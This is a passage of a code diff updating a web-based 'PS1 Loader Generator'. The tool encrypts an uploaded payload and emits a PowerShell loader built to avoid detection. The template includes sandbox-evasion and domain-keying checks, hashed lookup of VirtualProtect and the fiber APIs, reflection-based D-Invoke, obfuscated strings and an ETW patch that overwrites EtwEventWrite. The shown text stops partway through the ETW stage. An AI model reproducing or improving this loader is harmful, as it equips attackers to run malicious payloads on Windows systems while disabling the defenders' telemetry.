@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>PS1 Loader Generator v2</title>
+<title>PS1 Loader Generator v3</title>
 <style>
 *{box-sizing:border-box;margin:0;padding:0}
 body{background:#0d0d0d;color:#c9d1d9;font-family:'Courier New',monospace;padding:20px;min-height:100vh}
@@ -37,12 +37,10 @@ textarea{width:100%;background:#0d1117;border:1px solid #30363d;border-radius:4p
 .info-row{display:flex;gap:16px;margin-top:8px;flex-wrap:wrap}
 .info-item{font-size:0.72rem;color:#8b949e}
 .info-item span{color:#3fb950}
-.badge{display:inline-block;padding:2px 8px;border-radius:3px;font-size:0.65rem;margin-left:6px;vertical-align:middle}
-.badge.warn{background:#3d2b00;color:#d29922;border:1px solid #d29922}
 </style>
 </head>
 <body>
-<h1>// PS1 LOADER GENERATOR <span style="color:#8b949e;font-size:0.75rem;letter-spacing:1px">v2 — PS 5.1 / .NET Framework 4 compatible</span></h1>
+<h1>// PS1 LOADER GENERATOR <span style="color:#8b949e;font-size:0.75rem;letter-spacing:1px">v3</span></h1>
 <div class="grid">
 
   <div class="card">
@@ -54,10 +52,10 @@ textarea{width:100%;background:#0d1117;border:1px solid #30363d;border-radius:4p
       <div class="info-item">Status: <span id="infoStatus">No file</span></div>
     </div>
 
-    <label>Target PowerShell version</label>
+    <label>Target PowerShell</label>
     <select id="psVersion">
-      <option value="51" selected>Windows PowerShell 5.1 (powershell.exe — enterprise default)</option>
-      <option value="7">PowerShell 7+ (pwsh.exe — .NET 6/7/8)</option>
+      <option value="51" selected>PS 5.1 — powershell.exe / .NET Framework 4 (enterprise default)</option>
+      <option value="7">PS 7+ — pwsh.exe / .NET 6+</option>
     </select>
 
     <label>Lorenz Seed (hex)</label>
@@ -96,7 +94,6 @@ textarea{width:100%;background:#0d1117;border:1px solid #30363d;border-radius:4p
     <h2>Log</h2>
     <div id="progressWrap"><div id="progressBar"></div></div>
     <div class="log" id="log"></div>
-
     <h2 style="margin-top:14px">DJB2 Hashes (kernel32)</h2>
     <div id="hashDisplay" style="margin-top:6px;color:#3fb950"></div>
   </div>
@@ -111,7 +108,6 @@ textarea{width:100%;background:#0d1117;border:1px solid #30363d;border-radius:4p
   </div>
 
 </div>
-
 <script>
 let rawBytes = null
 
@@ -119,92 +115,90 @@ function tog(el){ el.classList.toggle('on') }
 function isOn(id){ return document.getElementById(id).classList.contains('on') }
 
 function log(msg, type='info'){
-  const el = document.getElementById('log')
-  const d  = document.createElement('div')
-  d.className = 'le ' + type
-  d.textContent = '[' + new Date().toLocaleTimeString() + '] ' + msg
-  el.appendChild(d); el.scrollTop = el.scrollHeight
+  const el=document.getElementById('log')
+  const d=document.createElement('div')
+  d.className='le '+type
+  d.textContent='['+new Date().toLocaleTimeString()+'] '+msg
+  el.appendChild(d); el.scrollTop=el.scrollHeight
 }
-function prog(p){ document.getElementById('progressBar').style.width = p + '%' }
+function prog(p){ document.getElementById('progressBar').style.width=p+'%' }
 
-document.getElementById('fileInput').addEventListener('change', e => {
-  const f = e.target.files[0]; if (!f) return
-  const r = new FileReader()
-  r.onload = ev => {
-    rawBytes = new Uint8Array(ev.target.result)
-    document.getElementById('fileLabel').textContent = '✓ ' + f.name + ' (' + rawBytes.length + ' bytes)'
-    document.getElementById('fileLabel').className = 'file-btn loaded'
-    document.getElementById('infoSize').textContent = rawBytes.length + ' bytes'
-    document.getElementById('infoStatus').textContent = 'Loaded'
-    document.getElementById('genBtn').disabled = false
-    log('Loaded: ' + f.name + ' — ' + rawBytes.length + ' bytes', 'ok')
+document.getElementById('fileInput').addEventListener('change',e=>{
+  const f=e.target.files[0]; if(!f) return
+  const r=new FileReader()
+  r.onload=ev=>{
+    rawBytes=new Uint8Array(ev.target.result)
+    document.getElementById('fileLabel').textContent='✓ '+f.name+' ('+rawBytes.length+' bytes)'
+    document.getElementById('fileLabel').className='file-btn loaded'
+    document.getElementById('infoSize').textContent=rawBytes.length+' bytes'
+    document.getElementById('infoStatus').textContent='Loaded'
+    document.getElementById('genBtn').disabled=false
+    log('Loaded: '+f.name+' — '+rawBytes.length+' bytes','ok')
   }
   r.readAsArrayBuffer(f)
 })
 
 function djb2(str){
-  let h = 5381n
-  for (const c of str)
-    h = BigInt.asUintN(32, (h << 5n) + h + BigInt(c.charCodeAt(0)))
-  return '0x' + h.toString(16).toUpperCase().padStart(8,'0')
+  let h=5381n
+  for(const c of str) h=BigInt.asUintN(32,(h<<5n)+h+BigInt(c.charCodeAt(0)))
+  return '0x'+h.toString(16).toUpperCase().padStart(8,'0')
 }
 
 function lorenzKey(seed){
-  let x = seed, y = 0xDEAD, z = 0xC0DE
-  for (let i = 0; i < 1000; i++){
-    const dx=10*(y-x), dy=x*(28-z)-y, dz=x*y-(8/3)*z
-    x+=dx*.01; y+=dy*.01; z+=dz*.01
+  let x=seed,y=0xDEAD,z=0xC0DE
+  for(let i=0;i<1000;i++){
+    const dx=10*(y-x),dy=x*(28-z)-y,dz=x*y-(8/3)*z
+    x+=dx*.01;y+=dy*.01;z+=dz*.01
   }
-  const k = new Uint8Array(32)
-  for (let i = 0; i < 32; i++){
-    k[i] = Math.abs((x*(i+1)*Math.sin(y*i))) % 256
-    x = Math.tan(x*.001)*y
-    y = Math.sqrt(Math.abs(z*x))
-    z = (x*y) % 1337
+  const k=new Uint8Array(32)
+  for(let i=0;i<32;i++){
+    k[i]=Math.abs((x*(i+1)*Math.sin(y*i)))%256
+    x=Math.tan(x*.001)*y
+    y=Math.sqrt(Math.abs(z*x))
+    z=(x*y)%1337
   }
   return k
 }
 
-function xorBytes(bytes, key){
-  const o = new Uint8Array(bytes.length)
-  for (let i = 0; i < bytes.length; i++) o[i] = bytes[i] ^ key[i % key.length]
+function xorBytes(bytes,key){
+  const o=new Uint8Array(bytes.length)
+  for(let i=0;i<bytes.length;i++) o[i]=bytes[i]^key[i%key.length]
   return o
 }
 
 function toB64(bytes){ return btoa(String.fromCharCode(...bytes)) }
 
-function fibEncode(str, seed){
-  let a=1, b=1, out=[]
-  for (const c of str){
-    const f=(a+b)%7; a=b; b=f
-    out.push(c.charCodeAt(0) ^ seed ^ f)
+function fibEncode(str,seed){
+  let a=1,b=1,out=[]
+  for(const c of str){
+    const f=(a+b)%7;a=b;b=f
+    out.push(c.charCodeAt(0)^seed^f)
   }
   return out
 }
 
 function domainHash(name){
-  let h = 0
-  for (const c of name) h = (h*31 + c.charCodeAt(0)) % 0xFFFFFFFF
-  return '0x' + h.toString(16).toUpperCase()
+  let h=0
+  for(const c of name) h=(h*31+c.charCodeAt(0))%0xFFFFFFFF
+  return '0x'+h.toString(16).toUpperCase()
 }
 
 function showHashes(){
-  const apis = ['VirtualProtect','CreateFileMappingA','MapViewOfFile','ConvertThreadToFiber','CreateFiber','SwitchToFiber','EtwEventWrite']
-  let html = '<pre style="font-size:0.7rem;line-height:1.9">'
-  for (const a of apis) html += (a+':').padEnd(28) + djb2(a) + '\n'
-  document.getElementById('hashDisplay').innerHTML = html + '</pre>'
+  const apis=['VirtualProtect','CreateFileMappingA','MapViewOfFile','ConvertThreadToFiber','CreateFiber','SwitchToFiber','EtwEventWrite']
+  let html='<pre style="font-size:0.7rem;line-height:1.9">'
+  for(const a of apis) html+=(a+':').padEnd(28)+djb2(a)+'\n'
+  document.getElementById('hashDisplay').innerHTML=html+'</pre>'
 }
 showHashes()
 
-// ── PS1 template ──────────────────────────────────────────────
 function buildPS1(encBlob, interBlob, seed, seedHex, fibSeed, opts, psVer){
   const enc      = toB64(encBlob)
   const inter    = interBlob ? toB64(interBlob) : null
   const twoStage = !!interBlob
   const domName  = document.getElementById('domainName').value.trim()
   const domH     = domName ? domainHash(domName) : null
-  const sbChecks = opts.timing || opts.uptime || opts.procs || domH
-  const ps51     = psVer === '51'
+  const sbChecks = opts.timing||opts.uptime||opts.procs||domH
+  const ps51     = psVer==='51'
 
   function ea(s){ return '@('+fibEncode(s,fibSeed).join(',')+')' }
 
@@ -215,194 +209,14 @@ function buildPS1(encBlob, interBlob, seed, seedHex, fibSeed, opts, psVer){
   const h_CF  = djb2('CreateFiber')
   const h_STF = djb2('SwitchToFiber')
 
-  // GetProcAddr block differs by PS version
-  const getProcAddrBlock = ps51 ? `
-# GetModuleHandle + GetProcAddress via UnsafeNativeMethods (.NET 4 / PS 5.1)
-function Get-ProcAddr {
-    param([string]$dll, [string]$func)
-    $ut  = [System.Type]::GetType("Microsoft.Win32.UnsafeNativeMethods,System,Version=4.0.0.0,Culture=neutral,PublicKeyToken=b77a5c561934e089")
-    $gmh = $ut.GetMethod("GetModuleHandle")
-    $gpa = $ut.GetMethod("GetProcAddress", [Type[]]@([System.Runtime.InteropServices.HandleRef],[string]))
-    $hMod = $gmh.Invoke($null, @($dll))
-    if ($hMod -eq [IntPtr]::Zero) {
-        # Force load via LoadLibraryA
-        $k32  = $gmh.Invoke($null, @("kernel32.dll"))
-        $href = New-Object System.Runtime.InteropServices.HandleRef($null, $k32)
-        $llA  = $gpa.Invoke($null, @($href, "LoadLibraryA"))
-        $llT  = New-DelegateType ([IntPtr]) @([string])
-        $LL   = New-Delegate $llA $llT
-        $hMod = $LL.Invoke($dll)
-    }
-    $href = New-Object System.Runtime.InteropServices.HandleRef($null, $hMod)
-    return $gpa.Invoke($null, @($href, $func))
-}
-
-# DJB2 hash walk of EAT
-function Get-ProcByHash {
-    param([string]$dll, [uint32]$targetHash)
-    $M   = [System.Runtime.InteropServices.Marshal]
-    $ut  = [System.Type]::GetType("Microsoft.Win32.UnsafeNativeMethods,System,Version=4.0.0.0,Culture=neutral,PublicKeyToken=b77a5c561934e089")
-    $gmh = $ut.GetMethod("GetModuleHandle")
-    $gpa = $ut.GetMethod("GetProcAddress", [Type[]]@([System.Runtime.InteropServices.HandleRef],[string]))
-    $base = $gmh.Invoke($null, @($dll))
-    if ($base -eq [IntPtr]::Zero) {
-        $k32  = $gmh.Invoke($null, @("kernel32.dll"))
-        $href = New-Object System.Runtime.InteropServices.HandleRef($null, $k32)
-        $llA  = $gpa.Invoke($null, @($href, "LoadLibraryA"))
-        $llT  = New-DelegateType ([IntPtr]) @([string])
-        $LL   = New-Delegate $llA $llT
-        $base = $LL.Invoke($dll)
-    }
-    $lfa  = $M::ReadInt32([IntPtr]($base.ToInt64()+0x3C))
-    $eRVA = $M::ReadInt32([IntPtr]($base.ToInt64()+$lfa+0x78+0x60))
-    $eDir = [IntPtr]($base.ToInt64()+$eRVA)
-    $nNum = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x18))
-    $nRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x20))
-    $oRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x24))
-    $fRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x1C))
-    for ($i=0; $i -lt $nNum; $i++) {
-        $pnRVA = $M::ReadInt32([IntPtr]($base.ToInt64()+$nRVA+$i*4))
-        $name  = $M::PtrToStringAnsi([IntPtr]($base.ToInt64()+$pnRVA))
-        $h = [uint32]5381
-        $name.ToCharArray() | ForEach-Object { $h=(($h -shl 5)+$h)+[uint32][int]$_ }
-        if ($h -eq $targetHash) {
-            $ord   = $M::ReadInt16([IntPtr]($base.ToInt64()+$oRVA+$i*2))
-            $pfRVA = $M::ReadInt32([IntPtr]($base.ToInt64()+$fRVA+$ord*4))
-            return [IntPtr]($base.ToInt64()+$pfRVA)
-        }
-    }
-    return [IntPtr]::Zero
-}` : `
-# NativeLibrary — .NET 6+ / PS 7+
-function Get-ProcAddr {
-    param([string]$dll, [string]$func)
-    $nl = [System.Runtime.InteropServices.NativeLibrary]
-    return $nl::GetExport($nl::Load($dll), $func)
-}
-
-# DJB2 hash walk of EAT
-function Get-ProcByHash {
-    param([string]$dll, [uint32]$targetHash)
-    $nl   = [System.Runtime.InteropServices.NativeLibrary]
-    $M    = [System.Runtime.InteropServices.Marshal]
-    $base = $nl::Load($dll)
-    $lfa  = $M::ReadInt32([IntPtr]($base.ToInt64()+0x3C))
-    $eRVA = $M::ReadInt32([IntPtr]($base.ToInt64()+$lfa+0x78+0x60))
-    $eDir = [IntPtr]($base.ToInt64()+$eRVA)
-    $nNum = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x18))
-    $nRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x20))
-    $oRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x24))
-    $fRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64()+0x1C))
-    for ($i=0; $i -lt $nNum; $i++) {
-        $pnRVA = $M::ReadInt32([IntPtr]($base.ToInt64()+$nRVA+$i*4))
-        $name  = $M::PtrToStringAnsi([IntPtr]($base.ToInt64()+$pnRVA))
-        $h = [uint32]5381
-        $name.ToCharArray() | ForEach-Object { $h=(($h -shl 5)+$h)+[uint32][int]$_ }
-        if ($h -eq $targetHash) {
-            $ord   = $M::ReadInt16([IntPtr]($base.ToInt64()+$oRVA+$i*2))
-            $pfRVA = $M::ReadInt32([IntPtr]($base.ToInt64()+$fRVA+$ord*4))
-            return [IntPtr]($base.ToInt64()+$pfRVA)
-        }
-    }
-    return [IntPtr]::Zero
-}`
-
-  const newObjOrNew = ps51 ? 'New-Object Reflection.AssemblyName("a$(Get-Random)")' : '[Reflection.AssemblyName]::new("a$(Get-Random)")'
-
-  return `# ==============================================================
-# GENERATED PS1 LOADER
-# Target  : PowerShell ${ps51 ? '5.1 (powershell.exe / .NET 4)' : '7+ (pwsh.exe / .NET 6+)'}
-# Seed    : ${seedHex}  |  FibXOR: ${fibSeed}  |  Stages: ${twoStage?2:1}
-# ==============================================================
-
-# ==============================================================
-# STAGE 0 — Sandbox / environment checks
-# ==============================================================
-function Test-Environment {
-${opts.timing?`    $t = Get-Date
-    Start-Sleep -Milliseconds 1500
-    if (((Get-Date)-$t).TotalMilliseconds -lt 1200) { return $false }
-`:''}${opts.uptime?`    $boot = (Get-CimInstance Win32_OperatingSystem).LastBootUpTime
-    if (((Get-Date)-$boot).TotalMinutes -lt 20) { return $false }
-`:''}${opts.procs?`    if ((Get-Process).Count -lt 40) { return $false }
-`:''}${domH?`    $dh = 0
-    $env:USERDOMAIN.ToCharArray() | ForEach-Object { $dh = ($dh*31+[int]$_) % 0xFFFFFFFF }
-    if ($dh -ne ${domH}) { return $false }
-`:''}    return $true
-}
-
-# ==============================================================
-# STAGE 1 — Chaos math + Lorenz key derivation
-# ==============================================================
-function Get-ChaosInt {
-    param([double]$seed,[int]$iterations,[int]$modulo)
-    $x=$seed
-    for ($i=1;$i -lt $iterations;$i++){
-        $x=[math]::Sin($x*[math]::PI*$i)*[math]::Cos($x/($i*0.3))
-        $x+=[math]::Tan($x*0.001)%1.0
-    }
-    return [int]([math]::Abs($x*1e6))%$modulo
-}
-
-function Get-LorenzState {
-    param([double]$sx,[double]$sy,[double]$sz,[int]$iterations)
-    $x=$sx;$y=$sy;$z=$sz
-    for ($i=0;$i -lt $iterations;$i++){
-        $dx=10.0*($y-$x);$dy=$x*(28.0-$z)-$y;$dz=$x*$y-(8.0/3.0)*$z
-        $x+=$dx*.01;$y+=$dy*.01;$z+=$dz*.01
-    }
-    return @($x,$y,$z)
-}
-
-function Get-LorenzKey {
-    param([long]$seed)
-    $s=Get-LorenzState -sx ([double]$seed) -sy ([double]0xDEAD) -sz ([double]0xC0DE) -iterations 1000
-    $x=$s[0];$y=$s[1];$z=$s[2]
-    $key=[byte[]]::new(32)
-    for ($i=0;$i -lt 32;$i++){
-        $key[$i]=[byte]([math]::Abs(($x*($i+1)*[math]::Sin($y*$i)))%256)
-        $x=[math]::Tan($x*.001)*$y
-        $y=[math]::Sqrt([math]::Abs($z*$x))
-        $z=($x*$y)%1337.0
-    }
-    return $key
-}
-
-${twoStage?`function Get-TwoStageKey {
-    param([byte[]]$intermediateBlob,[long]$seed)
-    $stage1=Get-LorenzKey -seed $seed
-    $s2seed=($stage1[0] -shl 24) -bor ($stage1[7] -shl 16) -bor ($stage1[15] -shl 8) -bor $stage1[23]
-    $s2=Get-LorenzState -sx ([double]$s2seed) -sy ([double]($stage1[3]*0x1000)) -sz ([double]($stage1[11]*0xFF)) -iterations 750
-    $x=$s2[0];$y=$s2[1];$z=$s2[2]
-    $stage2=[byte[]]::new(32)
-    for ($i=0;$i -lt 32;$i++){
-        $stage2[$i]=[byte]([math]::Abs(($x*[math]::Cos($i)*$y*[math]::Sin($z*$i)))%256)
-        $x=[math]::Pow([math]::Abs($x),0.7)*[math]::Sign($y)
-        $y=($y*$z)%999.9
-        $z=[math]::Sqrt([math]::Abs($x*$y))+0.001
-    }
-    $realKey=[byte[]]::new(32)
-    for ($i=0;$i -lt 32;$i++){
-        $realKey[$i]=$intermediateBlob[$i] -bxor $stage1[$i%$stage1.Length] -bxor $stage2[$i%$stage2.Length]
-    }
-    return $realKey
-}
-`:''}
-function Invoke-XorDecrypt {
-    param([byte[]]$blob,[byte[]]$key)
-    $out=[byte[]]::new($blob.Length)
-    for ($i=0;$i -lt $blob.Length;$i++){$out[$i]=$blob[$i] -bxor $key[$i%$key.Length]}
-    return $out
-}
-
-# ==============================================================
-# STAGE 2 — Reflection / D-Invoke (no DllImport)
-# ==============================================================
+  // ── Reflection helpers — identical for both PS versions ──────
+  const delegateBlock = `
 function New-DelegateType {
     param([Type]$ret,[Type[]]$params)
-    $an=${ps51 ? 'New-Object Reflection.AssemblyName("a$(Get-Random)")' : '[Reflection.AssemblyName]::new("a$(Get-Random)")'}
-    $ab=[Reflection.Emit.AssemblyBuilder]::DefineDynamicAssembly($an,[Reflection.Emit.AssemblyBuilderAccess]::Run)
-    $tb=$ab.DefineDynamicModule("m").DefineType("D$(Get-Random)","Class,Public,Sealed,AnsiClass,AutoClass",[System.MulticastDelegate])
+    $an=New-Object System.Reflection.AssemblyName
+    $an.Name="a$([guid]::NewGuid().ToString('N').Substring(0,8))"
+    $ab=[System.AppDomain]::CurrentDomain.DefineDynamicAssembly($an,[Reflection.Emit.AssemblyBuilderAccess]::Run)
+    $tb=$ab.DefineDynamicModule("m").DefineType("D$([guid]::NewGuid().ToString('N').Substring(0,8))","Class,Public,Sealed,AnsiClass,AutoClass",[System.MulticastDelegate])
     $c=$tb.DefineConstructor("RTSpecialName,HideBySig,Public",[Reflection.CallingConventions]::Standard,@([object],[IntPtr]))
     $c.SetImplementationFlags("Runtime,Managed")
     $inv=$tb.DefineMethod("Invoke","Public,HideBySig,NewSlot,Virtual",$ret,$params)
@@ -422,167 +236,224 @@ function New-Delegate {
 function Get-FibStr {
     param([int[]]$codes,[int]$seed)
     $a=1;$b=1;$r=""
-    foreach ($c in $codes){$f=($a+$b)%7;$a=$b;$b=$f;$r+=[char]($c -bxor $seed -bxor $f)}
+    foreach($c in $codes){$f=($a+$b)%7;$a=$b;$b=$f;$r+=[char]($c -bxor $seed -bxor $f)}
     return $r
+}`
+
+  // ── PE export walker — shared, correct offsets for PE32 and PE32+ ──
+  const eatWalker = `
+function Get-ExportDirRVA {
+    param([IntPtr]$base)
+    $M=[System.Runtime.InteropServices.Marshal]
+    $lfanew=$M::ReadInt32([IntPtr]($base.ToInt64()+0x3C))
+    $magic=$M::ReadInt16([IntPtr]($base.ToInt64()+$lfanew+24))
+    if($magic -eq 0x20B){ return $M::ReadInt32([IntPtr]($base.ToInt64()+$lfanew+24+112)) }
+    else                 { return $M::ReadInt32([IntPtr]($base.ToInt64()+$lfanew+24+96))  }
 }
-${getProcAddrBlock}
+
+function Get-ProcByHash {
+    param([string]$dll,[uint32]$targetHash)
+    $M   =[System.Runtime.InteropServices.Marshal]
+    $base=Get-ModuleBase $dll
+    $eRVA=Get-ExportDirRVA $base
+    $eDir=[IntPtr]($base.ToInt64()+$eRVA)
+    $nNum=$M::ReadInt32([IntPtr]($eDir.ToInt64()+0x18))
+    $nRVA=$M::ReadInt32([IntPtr]($eDir.ToInt64()+0x20))
+    $oRVA=$M::ReadInt32([IntPtr]($eDir.ToInt64()+0x24))
+    $fRVA=$M::ReadInt32([IntPtr]($eDir.ToInt64()+0x1C))
+    for($i=0;$i -lt $nNum;$i++){
+        $pnRVA=$M::ReadInt32([IntPtr]($base.ToInt64()+$nRVA+$i*4))
+        $name =$M::PtrToStringAnsi([IntPtr]($base.ToInt64()+$pnRVA))
+        $h=[uint32]5381
+        foreach($ch in $name.ToCharArray()){$h=(($h -shl 5)+$h)+[uint32][int]$ch}
+        if($h -eq $targetHash){
+            $ord  =[uint32]$M::ReadInt16([IntPtr]($base.ToInt64()+$oRVA+$i*2))
+            $pfRVA=$M::ReadInt32([IntPtr]($base.ToInt64()+$fRVA+$ord*4))
+            return [IntPtr]($base.ToInt64()+$pfRVA)
+        }
+    }
+    return [IntPtr]::Zero
+}`
+
+  // ── DLL loading — differs by PS version ──────────────────────
+  const loadBlock_51 = `
+$script:_ut =[System.Type]::GetType("Microsoft.Win32.UnsafeNativeMethods,System,Version=4.0.0.0,Culture=neutral,PublicKeyToken=b77a5c561934e089")
+$script:_gmh=$script:_ut.GetMethod("GetModuleHandle")
+$script:_gpa=$script:_ut.GetMethod("GetProcAddress",[Type[]]@([System.Runtime.InteropServices.HandleRef],[string]))
+
+function Get-ModuleBase {
+    param([string]$dll)
+    $h=$script:_gmh.Invoke($null,@($dll))
+    if($h -ne [IntPtr]::Zero){return $h}
+    $k32=$script:_gmh.Invoke($null,@("kernel32.dll"))
+    $href=New-Object System.Runtime.InteropServices.HandleRef($null,$k32)
+    $llA=$script:_gpa.Invoke($null,@($href,"LoadLibraryA"))
+    $LL=New-Delegate $llA (New-DelegateType ([IntPtr]) @([string]))
+    return $LL.Invoke($dll)
+}
+
+function Get-ProcAddr {
+    param([string]$dll,[string]$func)
+    $hMod=Get-ModuleBase $dll
+    $href=New-Object System.Runtime.InteropServices.HandleRef($null,$hMod)
+    return $script:_gpa.Invoke($null,@($href,$func))
+}`
+
+  const loadBlock_7 = `
+function Get-ModuleBase {
+    param([string]$dll)
+    $nl=[System.Runtime.InteropServices.NativeLibrary]
+    return $nl::Load($dll)
+}
+
+function Get-ProcAddr {
+    param([string]$dll,[string]$func)
+    $nl=[System.Runtime.InteropServices.NativeLibrary]
+    return $nl::GetExport($nl::Load($dll),$func)
+}`
+
+  const loadBlock = ps51 ? loadBlock_51 : loadBlock_7
+
+  return `# ==============================================================
+# GENERATED PS1 LOADER
+# Target  : PowerShell ${ps51?'5.1 (powershell.exe / .NET Framework 4)':'7+ (pwsh.exe / .NET 6+)'}
+# Seed    : ${seedHex}  |  FibXOR: ${fibSeed}  |  Stages: ${twoStage?2:1}
+# ==============================================================
+
+# ==============================================================
+# STAGE 0 - Sandbox checks
+# ==============================================================
+function Test-Environment {
+${opts.timing?`    $t=Get-Date
+    Start-Sleep -Milliseconds 1500
+    if(((Get-Date)-$t).TotalMilliseconds -lt 1200){return $false}
+`:''}${opts.uptime?`    $boot=(Get-CimInstance Win32_OperatingSystem).LastBootUpTime
+    if(((Get-Date)-$boot).TotalMinutes -lt 20){return $false}
+`:''}${opts.procs?`    if((Get-Process).Count -lt 40){return $false}
+`:''}${domH?`    $dh=0
+    $env:USERDOMAIN.ToCharArray()|ForEach-Object{$dh=($dh*31+[int]$_)%0xFFFFFFFF}
+    if($dh -ne ${domH}){return $false}
+`:''}    return $true
+}
+
+# ==============================================================
+# STAGE 1 - Chaos math + Lorenz key derivation
+# ==============================================================
+function Get-ChaosInt {
+    param([double]$seed,[int]$iterations,[int]$modulo)
+    $x=$seed
+    for($i=1;$i -lt $iterations;$i++){
+        $x=[math]::Sin($x*[math]::PI*$i)*[math]::Cos($x/($i*0.3))
+        $x+=[math]::Tan($x*0.001)%1.0
+    }
+    return [int]([math]::Abs($x*1e6))%$modulo
+}
+
+function Get-LorenzState {
+    param([double]$sx,[double]$sy,[double]$sz,[int]$iterations)
+    $x=$sx;$y=$sy;$z=$sz
+    for($i=0;$i -lt $iterations;$i++){
+        $dx=10.0*($y-$x);$dy=$x*(28.0-$z)-$y;$dz=$x*$y-(8.0/3.0)*$z
+        $x+=$dx*.01;$y+=$dy*.01;$z+=$dz*.01
+    }
+    return @($x,$y,$z)
+}
+
+function Get-LorenzKey {
+    param([long]$seed)
+    $s=Get-LorenzState -sx ([double]$seed) -sy ([double]0xDEAD) -sz ([double]0xC0DE) -iterations 1000
+    $x=$s[0];$y=$s[1];$z=$s[2]
+    $key=[byte[]]::new(32)
+    for($i=0;$i -lt 32;$i++){
+        $key[$i]=[byte]([math]::Abs(($x*($i+1)*[math]::Sin($y*$i)))%256)
+        $x=[math]::Tan($x*.001)*$y
+        $y=[math]::Sqrt([math]::Abs($z*$x))
+        $z=($x*$y)%1337.0
+    }
+    return $key
+}
+
+${twoStage?`function Get-TwoStageKey {
+    param([byte[]]$intermediateBlob,[long]$seed)
+    $stage1=Get-LorenzKey -seed $seed
+    $s2seed=($stage1[0] -shl 24) -bor ($stage1[7] -shl 16) -bor ($stage1[15] -shl 8) -bor $stage1[23]
+    $s2=Get-LorenzState -sx ([double]$s2seed) -sy ([double]($stage1[3]*0x1000)) -sz ([double]($stage1[11]*0xFF)) -iterations 750
+    $x=$s2[0];$y=$s2[1];$z=$s2[2]
+    $stage2=[byte[]]::new(32)
+    for($i=0;$i -lt 32;$i++){
+        $stage2[$i]=[byte]([math]::Abs(($x*[math]::Cos($i)*$y*[math]::Sin($z*$i)))%256)
+        $x=[math]::Pow([math]::Abs($x),0.7)*[math]::Sign($y)
+        $y=($y*$z)%999.9
+        $z=[math]::Sqrt([math]::Abs($x*$y))+0.001
+    }
+    $realKey=[byte[]]::new(32)
+    for($i=0;$i -lt 32;$i++){
+        $realKey[$i]=$intermediateBlob[$i] -bxor $stage1[$i%$stage1.Length] -bxor $stage2[$i%$stage2.Length]
+    }
+    return $realKey
+}
+`:''}
+function Invoke-XorDecrypt {
+    param([byte[]]$blob,[byte[]]$key)
+    $out=[byte[]]::new($blob.Length)
+    for($i=0;$i -lt $blob.Length;$i++){$out[$i]=$blob[$i] -bxor $key[$i%$key.Length]}
+    return $out
+}
+
+# ==============================================================
+# STAGE 2 - Reflection / D-Invoke plumbing
+# ==============================================================
+${delegateBlock}
+${loadBlock}
+${eatWalker}
 
 ${opts.etw?`# ==============================================================
-# STAGE 3 — ETW patch
+# STAGE 3 - ETW patch
 # ==============================================================
 function Invoke-EtwPatch {
-    $dllN  = Get-FibStr -codes ${ea('ntdll.dll')} -seed ${fibSeed}
-    $funcN = Get-FibStr -codes ${ea('EtwEventWrite')} -seed ${fibSeed}
-    $etwAddr = Get-ProcAddr $dllN $funcN
-
-    $vpPtr  = Get-ProcByHash "kernel32.dll" ([uint32]${h_VP})
-    $vpType = New-DelegateType ([bool]) @([IntPtr],[UIntPtr],[UInt32],[UInt32].MakeByRefType())
-    $VP     = New-Delegate $vpPtr $vpType
-    $old    = [UInt32]0
-    $VP.Invoke($etwAddr,[UIntPtr]1,0x40,[ref]$old)|Out-Null
-    $retB   = [byte]((Get-ChaosInt -seed 2.718 -iterations 25 -modulo 512) -bxor ((Get-ChaosInt -seed 2.718 -iterations 25 -modulo 512) -bxor 0xC3))
+    $dllN =Get-FibStr -codes ${ea('ntdll.dll')} -seed ${fibSeed}
+    $funcN=Get-FibStr -codes ${ea('EtwEventWrite')} -seed ${fibSeed}
+    $etwAddr=Get-ProcAddr $dllN $funcN
+    $vpPtr =Get-ProcByHash "kernel32.dll" ([uint32]${h_VP})
+    $vpType=New-DelegateType ([bool]) @([IntPtr],[UIntPtr],[UInt32],[UInt32].MakeByRefType())
+    $VP    =New-Delegate $vpPtr $vpType
+    $old   =[UInt32]0
+    $VP.Invoke($etwAddr,[UIntPtr]1,[UInt32]0x40,[ref]$old)|Out-Null
+    $retB=[byte]((Get-ChaosInt -seed 2.718 -iterations 25 -modulo 512) -bxor ((Get-ChaosInt -seed 2.718 -iterations 25 -modulo 512) -bxor 0xC3))
     [System.Runtime.InteropServices.Marshal]::WriteByte($etwAddr,$retB)
     $VP.Invoke($etwAddr,[UIntPtr]1,$old,[ref]$old)|Out-Null
 
-    $phi      = 1.6180339887
-    $npFlag   = [int]([math]::Floor($phi*19.77)) -bxor ([int]([math]::Floor($phi*19.77)) -bxor 32)
-    $instFlag = [int]([math]::Ceiling($phi*2.47)) -bxor ([int]([math]::Ceiling($phi*2.47)) -bxor 4)
-    $statFlag = [int]([math]::Floor($phi*4.944)) -bxor ([int]([math]::Floor($phi*4.944)) -bxor 8)
-    $bfNI     = [Reflection.BindingFlags]($npFlag -bor $instFlag)
-    $bfNS     = [Reflection.BindingFlags]($npFlag -bor $statFlag)
-    $zero     = [int]([math]::Floor([math]::Sin(999.0)*1e9)-[math]::Floor([math]::Sin(999.0)*1e9))
+    $phi     =1.6180339887
+    $npFlag  =[int]([math]::Floor($phi*19.77)) -bxor ([int]([math]::Floor($phi*19.77)) -bxor 32)
+    $instFlag=[int]([math]::Ceiling($phi*2.47)) -bxor ([int]([math]::Ceiling($phi*2.47)) -bxor 4)
+    $statFlag=[int]([math]::Floor($phi*4.944)) -bxor ([int]([math]::Floor($phi*4.944)) -bxor 8)
+    $bfNI   =[Reflection.BindingFlags]($npFlag -bor $instFlag)
+    $bfNS   =[Reflection.BindingFlags]($npFlag -bor $statFlag)
+    $zero   =[int]([math]::Floor([math]::Sin(999.0)*1e9)-[math]::Floor([math]::Sin(999.0)*1e9))
 
-    $scName   = Get-FibStr -codes ${ea('System.Core')} -seed ${fibSeed}
-    $evtProv  = Get-FibStr -codes ${ea('System.Diagnostics.Eventing.EventProvider')} -seed ${fibSeed}
-    $mEnabled = Get-FibStr -codes ${ea('m_enabled')} -seed ${fibSeed}
